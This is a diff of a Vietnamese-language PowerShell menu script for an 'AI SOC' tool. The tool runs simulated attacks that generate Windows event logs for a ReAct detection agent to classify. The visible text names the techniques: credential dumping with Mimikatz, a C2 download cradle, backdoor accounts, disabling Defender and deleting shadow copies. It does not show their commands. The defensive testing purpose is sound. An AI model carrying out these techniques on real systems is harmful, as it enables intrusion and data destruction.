+    Write-Host ' [OK] HOAN TAT DEMO 10!' -ForegroundColor Green
+    Write-Host ' -> ReAct Agent tu dong giai ma Base64 va ket luan NORMAL (0 Bao Gia)!' -ForegroundColor Cyan
     Write-Host '======================================================================' -ForegroundColor Green
 }
 
 # Menu tuong tac
 function Show-Menu {
     Clear-Host
-    Write-Host '======================================================================' -ForegroundColor Cyan
-    Write-Host '         WINLOG AI SOC - BO CONG CU 6+ DEMO MO PHONG TAN CONG         ' -ForegroundColor Cyan
-    Write-Host '======================================================================' -ForegroundColor Cyan
-    Write-Host ' Chon kich ban ban muon trinh dien (Demo) cho khach hang / danh gia:' -ForegroundColor White
-    Write-Host ''
-    Write-Host '  [1] Demo 1: Do mat khau Brute-Force (T1110) [Event 4625]' -ForegroundColor Yellow
-    Write-Host '  [2] Demo 2: PowerShell C2 Download Cradle (T1059.001) [Event 4104]' -ForegroundColor Yellow
-    Write-Host '  [3] Demo 3: Trich xuat mat khau bo nho Mimikatz (T1003) [Event 4104]' -ForegroundColor Yellow
-    Write-Host '  [4] Demo 4: Tao Backdoor User va Leo thang Admin (T1136/T1098) [Event 4688]' -ForegroundColor Yellow
-    Write-Host '  [5] Demo 5: Duy tri khoi dong Registry Run Persistence (T1547.001)' -ForegroundColor Yellow
-    Write-Host '  [6] Demo 6: FULL CHUOI TAN CONG TONG HOP APT (Multi-Stage Kill Chain)' -ForegroundColor Red
-    Write-Host '  --------------------------------------------------------------------' -ForegroundColor DarkGray
-    Write-Host '  [0] Demo 0: Hoat dong lanh tinh Normal (Chung minh AI khong bao gia)' -ForegroundColor Green
-    Write-Host '  [7] Kiem tra va Kich hoat Audit Policy Windows (Cho may moi)' -ForegroundColor Cyan
-    Write-Host '  [Q] Thoat' -ForegroundColor Gray
-    Write-Host '======================================================================' -ForegroundColor Cyan
-    $choice = Read-Host 'Nhap lua chon cua ban [0-7, Q] (Mac dinh: 6)'
+    Write-Host '==============================================================================' -ForegroundColor Cyan
+    Write-Host '     WINLOG AI SOC - BO 11 KICH BAN DEMO THUC CHIEN & KIEM THU REACT AGENT    ' -ForegroundColor Cyan
+    Write-Host '==============================================================================' -ForegroundColor Cyan
+    Write-Host '  [0]  Demo 0 : Hoat dong Van phong Lanh tinh (Benign Normal Baseline)' -ForegroundColor Green
+    Write-Host '  [1]  Demo 1 : Do mat khau Brute-Force (MITRE T1110) [Event 4625]' -ForegroundColor Yellow
+    Write-Host '  [2]  Demo 2 : PowerShell C2 Download Cradle (MITRE T1059.001) [Event 4104]' -ForegroundColor Yellow
+    Write-Host '  [3]  Demo 3 : Trich xuat mat khau bo nho Mimikatz (MITRE T1003) [Event 4104]' -ForegroundColor Yellow
+    Write-Host '  [4]  Demo 4 : Tao Backdoor User & Leo thang Admin (T1136/T1098) [Event 4688]' -ForegroundColor Yellow
+    Write-Host '  [5]  Demo 5 : Duy tri khoi dong Registry Run Persistence (MITRE T1547.001)' -ForegroundColor Yellow
+    Write-Host '  [6]  Demo 6 : FULL CHUOI TAN CONG TONG HOP APT (5-Stage Cyber Kill Chain)' -ForegroundColor Red
+    Write-Host '  [7]  Demo 7 : LOLBAS Proxy Execution: Certutil & Bitsadmin (MITRE T1218)' -ForegroundColor Yellow
+    Write-Host '  [8]  Demo 8 : Tat Windows Defender & Xoa Shadow Copy Ransomware (T1562/T1490)' -ForegroundColor Yellow
+    Write-Host '  [9]  Demo 9 : Scheduled Task Persistence & WMI Execution (T1053.005/T1047)' -ForegroundColor Yellow
+    Write-Host '  [10] Demo 10: Ca Bien Kho (Hard Negative: VS Code Base64 & Certutil SHA256)' -ForegroundColor Green
+    Write-Host '  ----------------------------------------------------------------------------' -ForegroundColor DarkGray
+    Write-Host '  [A]  Kiem tra va Kich hoat Audit Policy Windows' -ForegroundColor Cyan
+    Write-Host '  [Q]  Thoat' -ForegroundColor Gray
+    Write-Host '==============================================================================' -ForegroundColor Cyan
+    $choice = Read-Host 'Nhap lua chon cua ban [0-10, A, Q] (Mac dinh: 6)'
     if (-not $choice) { $choice = "6" }
     return $choice
 }
 
-# Dieu huong theo tham so dong lenh
 if ($Demo) {
     switch ($Demo) {
+        "0" { Run-Demo0; exit }
         "1" { Run-Demo1; exit }
         "2" { Run-Demo2; exit }
         "3" { Run-Demo3; exit }
         "4" { Run-Demo4; exit }
         "5" { Run-Demo5; exit }
         "6" { Run-Demo6; exit }
-        "0" { Run-Demo0; exit }
+        "7" { Run-Demo7; exit }
+        "8" { Run-Demo8; exit }
+        "9" { Run-Demo9; exit }
+        "10" { Run-Demo10; exit }
         "all" { Run-Demo6; exit }
     }
 }
@@ -350,18 +383,21 @@ if ($All) {
     exit
 }
 
-# Vong lap Menu
 while ($true) {
     $c = Show-Menu
     switch ($c.ToUpper()) {
+        "0" { Run-Demo0; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
         "1" { Run-Demo1; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
         "2" { Run-Demo2; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
         "3" { Run-Demo3; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
         "4" { Run-Demo4; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
         "5" { Run-Demo5; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
         "6" { Run-Demo6; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
-        "0" { Run-Demo0; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
-        "7" { Ensure-AuditPolicies; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
+        "7" { Run-Demo7; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
+        "8" { Run-Demo8; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
+        "9" { Run-Demo9; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
+        "10" { Run-Demo10; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
+        "A" { Ensure-AuditPolicies; Write-Host "`nNhan Enter de ve menu..."; Read-Host }
         "Q" { Write-Host "`nTam biet!"; exit }
         default { Write-Host "`nLua chon khong hop le!"; Start-Sleep -Seconds 1 }
     }
